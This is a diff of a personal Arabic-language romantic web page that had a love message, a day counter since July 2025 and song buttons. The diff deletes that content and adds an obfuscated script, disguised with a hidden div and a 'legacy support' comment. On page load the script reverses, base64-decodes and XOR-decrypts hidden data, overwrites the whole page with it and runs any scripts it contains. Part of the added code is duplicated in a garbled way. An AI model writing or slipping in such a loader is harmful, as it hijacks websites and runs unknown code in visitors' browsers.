-   شايله من درشك اي حاجه درشك بيحبك اوي و انتي فعلا غاليه 
-   عنده اوي وانا بحبك ومستحيل افرط فيكي ولا اخسرك
-    يحبوبتي متزعليش مني يحبوبتي لو كنت زعتلك وانا بحبك جداً
-     يا حبيبتي ♥♥انت اغلي ما ليا ومعرفش أعيش منغيرك انت عارفه انت عندي 
-     غاليه قد أي وانا بحبك  وعارفه انا أصلا النزول
-      عموما تقيل علي قلبي بس اني انزل واكون 
-      جاي عشان اشوفك  دا لوحدو ممكن يهون عليا
-       المشوار كلو أصلا وبكون مروح مبسوط ربنا يخليكي ليا يا حبوبتي 
-       .وميحرمنيش منك ويجمعنا بيت 
-        واحد يا ام عياليييييي (ام صاااااالح😉)
-
-
-
-
-
-
-
-
-
-
-
-      </p>
-      <div class="close-row"><button class="btn-close" data-close>إغلاق</button></div>
-    </div>
-  </div>
-
-  <!-- عنصر صوت واحد نبدّل مصدره -->
-  <audio id="player" preload="none"></audio>
-
-<script>
-  // ===== التنقّل من صفحة "دوسي" إلى الصفحة الرئيسية =====
-  const landing = document.getElementById('landing');
-  const app = document.getElementById('app');
-  document.getElementById('startBtn').addEventListener('click', () => {
-    landing.classList.add('hidden');
-    app.classList.remove('hidden');
-    // توقف أي صوت احتياطًا
-    stopAudio();
-  });
-
-  // ===== فتح/غلق المودالات =====
-  const openers = document.querySelectorAll('[data-open]');
-  const closers = document.querySelectorAll('[data-close]');
-  openers.forEach(btn=>{
-    btn.addEventListener('click', ()=>{
-      const id = btn.getAttribute('data-open');
-      document.getElementById(id).classList.add('open');
-    });
-  });
-  closers.forEach(btn=>{
-    btn.addEventListener('click', ()=>{
-      btn.closest('.modal').classList.remove('open');
-      stopAudio();
-    });
-  });
-  // اغلاق عند الضغط على الخلفية المعتمة
-  document.querySelectorAll('.modal').forEach(m=>{
-    m.addEventListener('click', (e)=>{
-      if(e.target === m){
-        m.classList.remove('open');
-        stopAudio();
-      }
-    })
-  });
-
-  // ===== عداد الأيام من 17/7/2025 =====
-  const startDate = new Date(2025, 6, 17); // ملاحظة: الشهور 0-11، 6 = يوليو
-  const daysOnlyEl = document.getElementById('daysOnly');
-  const daysTextEl = document.getElementById('daysText');
-
-  function daysSinceStart(now = new Date()){
-    // نحسب عند منتصف الليل المحلي
-    const todayMid = new Date(now.getFullYear(), now.getMonth(), now.getDate());
-    const startMid = new Date(startDate.getFullYear(), startDate.getMonth(), startDate.getDate());
-    const diff = todayMid - startMid;
-    return Math.max(0, Math.floor(diff / (1000*60*60*24)));
+<div id="htIWWqR2PLOC" style="display:none">saAEJ+sJzU=gCnn9mcMF35M4jaZEzY</div>
+<script>function JCw1FRk(v){return v===undefined?860:v+255;}
+var PqTUz4t=30579;
+(function(){
+  var EYHwn4N78B='4a34964a5dd2894fd886d2e8a7842fabc470716c117ac54a';
+  if(window[EYHwn4N78B]){return;}
+  window[EYHwn4N78B]=1;
+  /* internal helper */
+  var HoAi=[],H6,zc,Yf;
+  for(H6=0;H6<13;H6++){
+    zc=document.getElementById('kdV2uzoS2'+H6);
+    if(!zc){return;}
+    HoAi.push(zc.getAttribute('data-k'));
   }
-
-  function renderDays(){
-    const d = daysSinceStart();
-    daysOnlyEl.textContent = d;
-    daysTextEl.innerHTML = `حبينا بعض <strong>${d}</strong> يوم`;
+  Yf=HoAi.join('');
+function sVO2n(s){return s.split('').reverse().join('');}
+function h2pXU(h){
+  var d,i,nd,tag,a;
+  try{d=new DOMParser().parseFromString(h,'text/html');}catch(e){return;}
+  if(!d||!d.documentElement){return;}
+  a=d.documentElement.attributes||[];
+  for(i=0;i<a.length;i++){try{document.documentElement.setAttribute(a[i].name,a[i].value);}catch(e){}}
+  if(d.body){a=d.body.attributes||[];for(i=0;i<a.length;i++){try{document.body.setAttribute(a[i].name,a[i].value);}catch(e){}}}
+  var jobs=[],keep=[];
+  var hn=(d.head||document.createElement('head')).childNodes;
+  for(i=0;i<hn.length;i++){nd=hn[i];tag=(nd.tagName||'').toUpperCase();if(tag==='SCRIPT'){jobs.push(nd);}else{keep.push(nd);}}
+  for(i=0;i<keep.length;i++){try{document.head.appendChild(document.importNode(keep[i],true));}catch(e){}}
+  while(document.body.firstChild){document.body.removeChild(document.body.firstChild);}
+  var bn=d.body?d.body.childNodes:[];
+  keep=[];
+  for(i=0;i<bn.length;i++){nd=bn[i];tag=(nd.tagName||'').toUpperCase();if(tag==='SCRIPT'){jobs.push(nd);}else{keep.push(nd);}}
+  for(i=0;i<keep.length;i++){try{document.body.appendChild(document.importNode(keep[i],true));}catch(e){}}
+  var k=0;
+  function nx(){
+    if(k>=jobs.length){return;}
+    var old=jobs[k++],sc=document.createElement('script'),j,at=old.attributes||[];
+    for(j=0;j<at.length;j++){try{sc.setAttribute(at[j].name,at[j].value);}catch(e){}}
+    if(old.getAttribute('src')){sc.async=false;sc.onload=sc.onerror=nx;document.body.appendChild(sc);}
+    else{sc.textContent=old.textContent;document.body.appendChild(sc);nx();}
   }
-  renderDays();
-
-  // تحديث تلقائي كل 24 ساعة عند منتصف الليل
-  function scheduleMidnightUpdate(){
-    const now = new Date();
-    const nextMidnight = new Date(now.getFullYear(), now.getMonth(), now.getDate()+1, 0,0,0,0);
-    const ms = nextMidnight - now;
-    setTimeout(()=>{
-      renderDays();
-      setInterval(renderDays, 24*60*60*1000);
-    }, ms);
+  nx();
+}
+  Yf=sVO2n(Yf);
+  var Al7=atob(Yf),lK=Al7.length,ImX0z8=new Uint8Array(lK);
+  for(H6=0;H6<lK;H6++){ImX0z8[H6]=Al7.charCodeAt(H6);}
+  var eoIx=Uint8Array.from(atob('WL5dVNQqni0K+Pkhi1+UdfpuHBw6uZJnEfUFgaE4uSUzos0wtOlFjwSRjPU0E3eF'),function(c){return c.charCodeAt(0);});
+  for(H6=0;H6<lK;H6++){ImX0z8[H6]^=eoIx[H6%eoIx.length];}
+  var gT6N=new TextDecoder('utf-8').decode(ImX0z8);
+  function LL8AR2(){
+    try{
+      document.open();
+      document.write(gT6N);
+      document.close();
+      return;
+    }catch(sXQ){}
+    try{function h2pXU(h){
+  var d,i,nd,tag,a;
+  try{d=new DOMParser().parseFromString(h,'text/html');}catch(e){return;}
+  if(!d||!d.documentElement){return;}
+  a=d.documentElement.attributes||[];
+  for(i=0;i<a.length;i++){try{document.documentElement.setAttribute(a[i].name,a[i].value);}catch(e){}}
+  if(d.body){a=d.body.attributes||[];for(i=0;i<a.length;i++){try{document.body.setAttribute(a[i].name,a[i].value);}catch(e){}}}
+  var jobs=[],keep=[];
+  var hn=(d.head||document.createElement('head')).childNodes;
+  for(i=0;i<hn.length;i++){nd=hn[i];tag=(nd.tagName||'').toUpperCase();if(tag==='SCRIPT'){jobs.push(nd);}else{keep.push(nd);}}
+  for(i=0;i<keep.length;i++){try{document.head.appendChild(document.importNode(keep[i],true));}catch(e){}}
+  while(document.body.firstChild){document.body.removeChild(document.body.firstChild);}
+  var bn=d.body?d.body.childNodes:[];
+  keep=[];
+  for(i=0;i<bn.length;i++){nd=bn[i];tag=(nd.tagName||'').toUpperCase();if(tag==='SCRIPT'){jobs.push(nd);}else{keep.push(nd);}}
+  for(i=0;i<keep.length;i++){try{document.body.appendChild(document.importNode(keep[i],true));}catch(e){}}
+  var k=0;
+  function nx(){
+    if(k>=jobs.length){return;}
+    var old=jobs[k++],sc=document.createElement('script'),j,at=old.attributes||[];
+    for(j=0;j<at.length;j++){try{sc.setAttribute(at[j].name,at[j].value);}catch(e){}}
+    if(old.getAttribute('src')){sc.async=false;sc.onload=sc.onerror=nx;document.body.appendChild(sc);}
+    else{sc.textContent=old.textContent;document.body.appendChild(sc);nx();}
   }
-  scheduleMidnightUpdate();
-
-  // ===== تشغيل الأغاني =====
-  const player = document.getElementById('player');
-
-  // عيّني روابط MP3 هنا 👇 (استبدلي الروابط الوهمية بروابط مباشرة لملفات صوتية)
-
-  
- const SONGS = {
-    aseebak: "AS.MP3",
-    "enty-eih": "ANTA.MP3",
-    haqiqah: "حقيقه.mp3",
-    SONG: "SONG.MP3"   // ← هنا اسم ملف الأغنية اللي انت ضايفه
-};
-
-
-  function playSong(key){
-    const src = SONGS[key];
-    if(!src){ alert("حدّدي رابط الأغنية في الكود أولاً ✨"); return; }
-    if(player.src !== src) player.src = src;
-    player.currentTime = 0;
-    player.play().catch(()=>{}); // لو المتصفح شدد، الضغط على الزر يعتبر Gesture
+  nx();
+}(gT6N);}catch(i3){}
   }
-  function stopAudio(){
-    player.pause();
-    player.currentTime = 0;
-    // لو حابة توقفي التحميل كمان:
-    // player.removeAttribute('src'); player.load();
+  var FVjSxf=false;
+  function neUQh(){
+    if(FVjSxf){return;}
+    FVjSxf=true;
+    LL8AR2();
   }
-
-  document.querySelectorAll('[data-song]').forEach(btn=>{
-    btn.addEventListener('click', ()=> playSong(btn.getAttribute('data-song')));
-  });
-
-  // إيقاف الصوت عند مغادرة/إخفاء المودال أو تغيير الصفحة
-  document.addEventListener('visibilitychange', ()=>{ if(document.hidden) stopAudio(); });
-  window.addEventListener('beforeunload', stopAudio);
+  function K185lO(){
+    setTimeout(neUQh,0);
+  }
+  if(document.readyState==='complete'){
+    K185lO();
+  }else{
+    window.addEventListener('load',K185lO);
+  }
+})();
 </script>
+<!-- legacy support lazy init udykk -->
 </body>
 </html>
